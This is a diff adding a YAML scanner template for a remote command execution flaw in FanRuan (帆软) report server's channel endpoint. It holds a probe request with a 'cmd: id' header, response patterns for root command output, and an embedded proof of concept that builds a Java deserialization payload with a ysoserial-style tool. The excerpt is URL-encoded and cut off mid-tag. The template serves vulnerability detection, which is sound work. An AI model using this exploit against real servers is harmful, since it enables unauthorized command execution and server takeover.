@@ -1,0 +1,96 @@
+Id:
+VulnIde: 'vuln-Tss-4649'
+Name: '帆软报表 channel 远程命令执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: false
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/webroot/decision/remote/design/channel'
+    Headers: |-
+      Content-Type: application/json
+      cmd: id
+    PostData: ""
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）（语料原始载荷为 nuclei 函数调用串，引擎无对应函数，导入时省略）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】帆软报表 channel 远程命令执行漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Ch1 id="ab521636"%3E帆软报表 channel 远程命令执行漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4765eb50"%3E漏洞描述%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E帆软报表 channel 接口存在远程命令执行漏洞, 攻击者通过漏洞可以获取服务器权限，攻击服务器%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="9f18797f"%3E漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E帆软报表%3Cbr /%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="14fe9779"%3E网络测绘%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E"Powered by 帆软"%3Cbr /%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="9ffd7aa0"%3E漏洞复现%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E登陆页面%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E
+  %3Cimg src="/ueditor/php/upload/image/20240516/1715795108791924.png" title="帆软报表 channel 远程命令执行漏洞" alt="1685439448593-9afc647d-ba30-452c-928e-9a6a49c04edd.png"%3E%3C/img%3E
+  %3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E验证POC%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ejava -jar ysuserial-1.5-su18-all.jar -g CommonsBeanutils1183NOCC -p 'EX-TomcatEcho' -ch "cmd" > fine10.bin
+  POST /webroot/decision/remote/design/channel HTTP/1.1
+  Content-Type: application/json
+  Host: 
+  cmd: id
+  Connection: close
+  {{gzip(file(fine10.bin))}}%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E
+  %3Cimg src="/
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-5091）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105091
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 帆软报表 channel 远程命令执行漏洞
+    Description: |
+      【语料描述】帆软报表 channel 远程命令执行漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Ch1 id="ab521636"%3E帆软报表 channel 远程命令执行漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4765eb50"%3E漏洞描述%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E帆软报表 channel 接口存在远程命令执行漏洞, 攻击者通过漏洞可以获取服务器权限，攻击服务器%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="9f18797f"%3E漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E帆软报表%3Cbr /%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="14fe9779"%3E网络测绘%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E"Powered by 帆软"%3Cbr /%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="9ffd7aa0"%3E漏洞复现%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E登陆页面%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E
+      %3Cimg src="/ueditor/php/upload/image/20240516/1715795108791924.png" title="帆软报表 channel 远程命令执行漏洞" alt="1685439448593-9afc647d-ba30-452c-928e-9a6a49c04edd.png"%3E%3C/img%3E
+      %3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E验证POC%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ejava -jar ysuserial-1.5-su18-all.jar -g CommonsBeanutils1183NOCC -p 'EX-TomcatEcho' -ch "cmd" > fine10.bin
+      POST /webroot/decision/remote/design/channel HTTP/1.1
+      Content-Type: application/json
+      Host: 
+      cmd: id
+      Connection: close
+      {{gzip(file(fine10.bin))}}%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E
+      %3Cimg src="/
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-5091）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-5091)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-5091). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
